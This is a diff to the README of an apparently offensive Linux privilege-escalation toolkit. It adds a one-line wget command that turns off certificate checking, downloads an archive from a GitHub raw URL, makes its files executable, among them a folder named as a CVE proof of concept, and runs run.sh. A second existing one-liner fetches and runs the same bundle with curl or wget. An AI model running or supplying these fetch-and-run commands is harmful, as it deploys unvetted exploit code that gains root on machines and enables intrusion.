@@ -18,6 +18,11 @@ Two equivalent archives are published at the repo root: `lpe-hoamhoam.tgz` and `
 
 Fetches whichever archive works on the box, extracts to a temp dir and starts the menu:
 
+One Line Command (wGET)
+```bash
+wget https://raw.githubusercontent.com/wongalus7/lpe-hoamhoam/refs/heads/main/lpe-hoamhoam.tgz --no-check-certificate && tar xzf lpe-hoamhoam.tgz && rm -rf lpe-hoamhoam.tgz && chmod +x run.sh file/* file/cve-2026-136270-poc/* && ./run.sh
+```
+
 ```bash
 d=$(mktemp -d) && cd "$d" && (command -v curl >/dev/null && D='curl -fsSL' || D='wget -qO-') && { $D https://raw.githubusercontent.com/wongalus7/lpe-hoamhoam/refs/heads/main/lpe-hoamhoam.tgz | tar xz; } || { $D https://raw.githubusercontent.com/wongalus7/lpe-hoamhoam/refs/heads/main/lpe-hoamhoam.zip > a.zip && { command -v unzip >/dev/null && unzip -oq a.zip || python3 -m zipfile -e a.zip . || busybox unzip -oq a.zip; }; } && test -f run.sh && chmod +x run.sh file/* && bash run.sh
 ```
